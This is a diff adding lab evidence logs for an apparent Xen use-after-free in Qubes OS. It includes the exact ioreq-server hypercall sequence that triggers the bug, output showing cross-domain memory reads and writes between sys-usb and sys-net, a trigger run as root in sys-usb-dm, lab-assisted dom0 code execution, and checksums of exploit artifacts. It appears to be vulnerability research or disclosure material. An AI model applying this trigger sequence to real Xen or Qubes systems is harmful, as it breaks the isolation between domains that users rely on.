@@ -1,0 +1,142 @@
+LIVE LAB: Qubes OS 4.3.2 on AWS nested KVM (xen-hypervisor-4.19.6-6.fc41.x86_64, kernel-6.18.64-1.qubes.fc41.x86_64)
+TEST: XEN-419-M5-01 — Live host physical-page UAF, cross-domain read/write (sys-usb <-> sys-net), real sys-usb-dm trigger, and lab-assisted dom0 userspace code execution
+WORKING LIFECYCLE ORDER: create_ioreq_server -> set_ioreq_server_state(enabled=1) -> get_ioreq_server_info -> XENMEM_decrease_reservation(ioreq_gfn) -> destroy_ioreq_server
+CLAIM BOUNDARY: Demonstrates live host-page UAF, cross-domain R/W, real sys-usb-dm trigger, and lab-assisted dom0 code execution with controlled placement; NOT an unassisted standalone full-chain exploit (first-stage QEMU RCE, attacker-only allocator grooming, and live patched-Xen boot test remain separate).
+
+=== 1. Live same-MFN two-way alias after reallocation (sys-usb 0x18000 <-> stale 0xfeff0) (alias-sys-usb-console.log) ===
+map target=3 gfn=0x18000 va=0x7a45620db000 rc=0 errno=0 (none)
+read[0]=0x0000000000000000 read[1]=0x0000000000000000
+write[0]=0x1111222233334444 readback=0x1111222233334444
+NEW_MAP_RC=0
+map target=3 gfn=0xfeff0 va=0x7f2923bbd000 rc=0 errno=0 (none)
+read[0]=0x1111222233334444 read[1]=0x0000000000000000
+STALE_READ_RC=0
+map target=3 gfn=0xfeff0 va=0x757cb42f9000 rc=0 errno=0 (none)
+read[0]=0x1111222233334444 read[1]=0x0000000000000000
+write[0]=0x5555666677778888 readback=0x5555666677778888
+STALE_WRITE_RC=0
+map target=3 gfn=0x18000 va=0x760db651e000 rc=0 errno=0 (none)
+read[0]=0x5555666677778888 read[1]=0x0000000000000000
+NEW_READBACK_RC=0
+Name                                        ID   Mem VCPUs	State	Time(s)
+Domain-0                                     0  4080    16     r-----     180.6
+sys-net                                      1   384     2     -b----      79.8
+sys-net-dm                                   2   144     1     -b----       4.3
+sys-usb                                      3   284     2     -b----      74.3
+sys-usb-dm                                   4   144     1     -b----       4.0
+sys-firewall                                 5  3984     2     -b----     117.2
+sys-whonix                                   6   500     2     -b----     674.9
+
+=== 2. Live cross-domain HVM read (sys-usb reads sys-net marker 0x13572468deadbeef via stale 0xfeff0000) (cross-domain-hvm-read.log) ===
+[ 1370.521698] M501_MEM: address=0xfeff0000 before0=0x13572468deadbeef before1=0x00000000000000
+
+=== 3. Live cross-domain HVM write (sys-usb writes 0xfeedfacecafebeef, confirmed from dom0 on sys-net) (cross-domain-hvm-write.log) ===
+[ 1370.521698] M501_MEM: address=0xfeff0000 before0=0x13572468deadbeef before1=0x00000000000000
+[ 1392.977612] M501_MEM: address=0xfeff0000 before0=0x13572468deadbeef before1=0x00000000000000
+[ 1392.978885] M501_MEM: address=0xfeff0000 wrote=0xfeedfacecafebeef readback=0xfeedfacecafebeef
+map target=1 gfn=0x18000 va=0x7463ad3f4000 rc=0 errno=0 (none)
+read[0]=0xfeedfacecafebeef read[1]=0x0000000000000000
+Name                                        ID   Mem VCPUs	State	Time(s)
+Domain-0                                     0  4080    16     r-----     210.7
+sys-net                                      1   384     2     -b----      89.9
+sys-net-dm                                   2   144     1     -b----       5.0
+sys-usb                                      3   284     2     -b----     121.1
+sys-usb-dm                                   4   144     1     -b----       4.7
+sys-firewall                                 5  3984     2     -b----     133.7
+sys-whonix                                   6   500     2     r-----     885.9
+
+=== 4. Live M5-01 trigger executed as root inside real sys-usb-dm targeting sys-usb (domid 3) (stubdom-uaf-console.log) ===
+[2026-12-02 13:12:06] # [2026-12-02 13:12:27] /tmp/m501_remote uaf 3; echo STUBDOM_UAF_RC=$?
+[2026-12-02 13:12:27] create       rc=0 errno=0 (none)
+[2026-12-02 13:12:27] ioservid=1
+[2026-12-02 13:12:27] enable       rc=0 errno=0 (none)
+[2026-12-02 13:12:27] get_info     rc=0 errno=0 (none)
+[2026-12-02 13:12:27] ioreq_gfn=0xfeff0 bufioreq_gfn=0x0
+[2026-12-02 13:12:27] decrease     rc=1 nr_done=1 errno=0 (none)
+[2026-12-02 13:12:27] destroy      rc=0 errno=0 (none)
+[2026-12-02 13:12:27] M5-01 alternate sequence completed target=3 stale_gfn=0xfeff0
+[2026-12-02 13:12:27] NEXT: verify target is alive and prove reuse; this alone is not RCE.
+[2026-12-02 13:12:27] STUBDOM_UAF_RC=0
+
+=== 5. Live Xen dmesg during sys-usb-dm trigger (stubdom-uaf-xen.log) ===
+[  293.493234] audit: type=1113 audit(1796217130.299:199): pid=5474 uid=0 auid=0 ses=2 msg='op=login id=0 exe="/usr/libexec/openssh/sshd-session" hostname=? addr=UNKNOWN terminal=ssh res=success'
+
+[  310.628286] audit: type=1112 audit(1796217147.451:200): pid=5474 uid=0 auid=0 ses=2 msg='op=login id=0 exe="/usr/libexec/openssh/sshd-session" hostname=? addr=UNKNOWN terminal=ssh res=success'
+
+[  310.645906] audit: type=1105 audit(1796217147.451:201): pid=5474 uid=0 auid=0 ses=2 msg='op=login id=0 exe="/usr/libexec/openssh/sshd-session" hostname=? addr=UNKNOWN terminal=ssh res=success'
+
+[  310.666817] audit: type=2404 audit(1796217147.490:202): pid=5609 uid=0 auid=0 ses=2 msg='op=destroy kind=server fp=SHA256:d8:54:ab:d9:a8:01:66:a9:85:cd:f1:ab:e6:f9:ce:8a:b8:d6:93:d3:02:ab:81:21:45:0a:70:d0:9f:a2:e0:bd direction=? spid=5609 suid=0  exe="/usr/libexec/openssh/sshd-session" hostname=? addr=UNKNOWN terminal=? res=success'
+
+=== 6. Live lab-assisted dom0 userspace execution (stubdom-triggered, controlled dom0 page placement) (stubdom-rce-attempt.log) ===
+[  316.704515] M501_RCE: before=0xc3c3c3c3c3c3c031 payload_bytes=144
+[  316.706145] M501_RCE: after=0xff9cbf00000101b8 expected=0xff9cbf00000101b8
+---EXECVICTIM---
+EXECVICTIM_READY pid=5765 pfn=0x100000 va=0x72cdff776000 initial=0
+EXECVICTIM_RCE_RETURN pid=5765 iteration=52850 rc=0x1337
+---PROOF---
+-rw------- 1 root root 45 Dec  2 13:14 /root/m501-rce/RCE_PROOF
+M5-01 stale-HVM write reached dom0 userspace
+Name                                        ID   Mem VCPUs	State	Time(s)
+Domain-0                                     0  4080    16     r-----     127.0
+sys-net                                      1   384     2     -b----      54.5
+sys-net-dm                                   2   144     1     -b----       2.7
+sys-usb                                      3   284     2     -b----      84.8
+sys-usb-dm                                   4   144     1     -b----       2.7
+sys-firewall                                 5  3984     2     -b----      71.5
+sys-whonix                                   6   500     2     -b----     177.6
+
+=== 7. Live Xen dmesg during lab-assisted dom0 execution (stubdom-rce-attempt-xen.log) ===
+[  394.446126] audit: type=1113 audit(1796217231.251:224): pid=5474 uid=0 auid=0 ses=2 msg='op=login id=0 exe="/usr/libexec/openssh/sshd-session" hostname=? addr=UNKNOWN terminal=ssh res=success'
+
+[  405.873732] audit: type=1112 audit(1796217242.697:225): pid=5474 uid=0 auid=0 ses=2 msg='op=login id=0 exe="/usr/libexec/openssh/sshd-session" hostname=? addr=UNKNOWN terminal=ssh res=success'
+
+[  405.891710] audit: type=1105 audit(1796217242.697:226): pid=5474 uid=0 auid=0 ses=2 msg='op=login id=0 exe="/usr/libexec/openssh/sshd-session" hostname=? addr=UNKNOWN terminal=ssh res=success'
+
+[  405.912309] audit: type=2404 audit(1796217242.736:227): pid=5814 uid=0 auid=0 ses=2 msg='op=destroy kind=server fp=SHA256:d8:54:ab:d9:a8:01:66:a9:85:cd:f1:ab:e6:f9:ce:8a:b8:d6:93:d3:02:ab:81:21:45:0a:70:d0:9f:a2:e0:bd direction=? spid=5814 suid=0  exe="/usr/libexec/openssh/sshd-session" hostname=? addr=UNKNOWN terminal=? res=success'
+
+=== 8. SHA-256 checksums of remote AWS lab run artifacts (SHA256SUMS) ===
+3c508c08e8cdd190d21fd6a0cdd15f5cdee58ab151ec775200084c5147fc76b1  /srv/qubes-lab/runs/2026-12-02-m501-rce/alias-sys-usb-console.log
+4aedbf928ee14df213a1d59b8f678f9ae9adeda02b8a34fe41ca98d1edaf4cc6  /srv/qubes-lab/runs/2026-12-02-m501-rce/alias-sys-usb-xen.log
+b850cd8e69f82aaa87a261195677e14f39901997818f68b26d644aed5189a9c4  /srv/qubes-lab/runs/2026-12-02-m501-rce/cross-domain-console.log
+8be008d5cd07541e5f40c7b8b11c3bb01b14d73574c058276fd792d1d5d43707  /srv/qubes-lab/runs/2026-12-02-m501-rce/cross-domain-hvm-read.log
+860044db8e27665751d182736dc155ab9c3b8ee521e94725db44e79ff9094b7d  /srv/qubes-lab/runs/2026-12-02-m501-rce/cross-domain-hvm-write-xen.log
+6e195def2b5164a0432e05307c772bfad6cdf3956dc96aa55a61ad499cce974b  /srv/qubes-lab/runs/2026-12-02-m501-rce/cross-domain-hvm-write.log
+7ef28f63eafc11baa60bb5d3fdddde34c5bd7d454db68ae911dbeff7a1740272  /srv/qubes-lab/runs/2026-12-02-m501-rce/cross-domain-xen.log
+d8908c3f7a42dfd0a85be978aa70f40dbfa9cb0496eec5e85abd902d84c10a43  /srv/qubes-lab/runs/2026-12-02-m501-rce/ept-reclaim-console.log
+72d1fd4a99994eafabbcc0d7e16a7df2bc59bd010c52ff160b8a853296247daa  /srv/qubes-lab/runs/2026-12-02-m501-rce/ept-reclaim-xen.log
+2426850fb98c29520bec53025f51b8e712b1be4143661077ca1c66ecd07a94a1  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_execvictim
+fa3355a80e26051c5671566e40f035bd938b6489fd1e26d783800947b4d1dffb  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_execvictim.c
+6fa2202874898f272e741ebff36c34e0d68b1817082b197ab2de5068d3e5a80c  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_grantmap
+36b74ae472d5cd866c7dc689916a5a3c822b08b33f1926cd5d49bf082347d920  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_grantmap.c
+2543c56e9300b4ba9eb44eb45632ddda728c3d98dcd4ed2294892f74022f98ba  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_mem.c
+d8fac45240c9596be25080190b5e766bea2f1d683d9d6f8eecf7a15e35ae3486  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_payload.S
+89a4e26737de8e98c94683f768762b29988d79cc8c85f075b07dbd64939c99c2  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_payload.bin
+af19ac7d8adcbee7237a6d16ea93855772b1ed82c8e17e4f1633f46edc85e2f9  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_payload.disassembly
+c2bba1178e707f6e52c27c2aaa36541be5b11ddeb6aec26344372865dbacb957  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_payload.h
+0fb8a28e90d3b8b911d2162a4897b71e46d4f46643942f1bdcf203f39d047968  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_payload.o
+aff06ee345a66491318821eda1b5bd33753321f39c173764ae85bffb246625d9  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_rawmap.c
+304cb31d538b557a1e04f5b385459afe8c151a53fb7e186188efaf8fe841d131  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_rce.c
+a3ce41e3ea854262a0f9974e416feb92cd2529b72718116cb7537e8469d6a812  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_remote
+6806539d080f5c1c19a8f1bf8b35911644b121103309ea6db9d3e789949bd75e  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_remote.c
+56dc131b4c0b2fc4bc8b60714223ae9d27937fe23053122ebb97696f0c3d8f93  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_remote.gz
+540d11972884d18a75472629c1fec70ca907f7b7a2175c71adc63e0f64fe6174  /srv/qubes-lab/runs/2026-12-02-m501-rce/m501_remote.gz.b64
+607d5596cc6b8df10a99036ebb79d50e8d4bd4a9f8eeaa514a82637a1b853d68  /srv/qubes-lab/runs/2026-12-02-m501-rce/map-stale-sys-usb-console.log
+efd1175cc6589797a19b0124a369264e37f1df6bb2a227e7082a540712b86d6e  /srv/qubes-lab/runs/2026-12-02-m501-rce/map-stale-sys-usb-xen.log
+6c131e86f3b0713930022f0ec646a17100959089651e9a77c16667508e01a67d  /srv/qubes-lab/runs/2026-12-02-m501-rce/populate-sys-usb-console.log
+a12bb96047dd4747919de59262f79c2e8d1642a5347f4445475a86452664cb66  /srv/qubes-lab/runs/2026-12-02-m501-rce/populate-sys-usb-xen.log
+a907f99b7a16344f4a5155dbadee2afda55eaac6659bcacae03b2785b91546bf  /srv/qubes-lab/runs/2026-12-02-m501-rce/pre-rce-reboot-com1.log
+e7d6513c36b0bb6fcde318f876d8cf7ef7499e4f8ec4c82400d96229999a96ee  /srv/qubes-lab/runs/2026-12-02-m501-rce/rce-attempt-xen.log
+2c1abab3fd9e8327d66a32230efd1270b40efd2803415e47ae738c797958749f  /srv/qubes-lab/runs/2026-12-02-m501-rce/rce-attempt.log
+3f33931a7f2baa742878543ef9ef81e84fa15c69f1fac304d3190227fecce2c1  /srv/qubes-lab/runs/2026-12-02-m501-rce/rce-free-and-dom0-populate-xen.log
+c37e3525906f71a8ba10705104a48b2d61420bfa1d5dc3091e1262e07c825629  /srv/qubes-lab/runs/2026-12-02-m501-rce/rce-free-and-dom0-populate.log
+b7aba648fd5019b868e162ee68a2fce66e8a586f4036af2faf947b85253cd5bd  /srv/qubes-lab/runs/2026-12-02-m501-rce/rce-success-com1.log
+705053bab6b5a1a4165be0544bbf11e226039c517289fe61ddc39d0228aadb7f  /srv/qubes-lab/runs/2026-12-02-m501-rce/send-tools-stubdom.sh
+660a258876dd98c84b081b785ee27115995dca30aafa3dfeafaa6776f776c321  /srv/qubes-lab/runs/2026-12-02-m501-rce/stubdom-rce-attempt-xen.log
+1003efd9730b558ed8dfc419c1949a0401f91909488e1c333f67e9bda0076ea4  /srv/qubes-lab/runs/2026-12-02-m501-rce/stubdom-rce-attempt.log
+74cf2ecd66eab9dae01af7e2861b7cbef8f6258d3bfae4646e9053839ffea1c2  /srv/qubes-lab/runs/2026-12-02-m501-rce/stubdom-rce-dom0-populate.log
+30a980ec6d1e073c45ff2806afe29d1b79f0d64d4c186988582a00d61805acbe  /srv/qubes-lab/runs/2026-12-02-m501-rce/stubdom-uaf-console.log
+01d5841219386a2e3d4914a0261acfd2add7a5213b3547c569d6345502755df2  /srv/qubes-lab/runs/2026-12-02-m501-rce/stubdom-uaf-xen.log
+776f28e38bc0cbead1bc3ae3ac071ef153c61201b584d10b42d5c9adc0510a03  /srv/qubes-lab/runs/2026-12-02-m501-rce/tools.img
+869ad161d652d26caf75838d1a1ff45abcc0466e67c54c6b692cdce03c653f96  /srv/qubes-lab/runs/2026-12-02-m501-rce/uaf-sys-usb-console.log
+d5356cb16dc0ad2efdbae1d9615554972f6b5d074154f1d107a9136569f4e95c  /srv/qubes-lab/runs/2026-12-02-m501-rce/uaf-sys-usb-xen.log
+
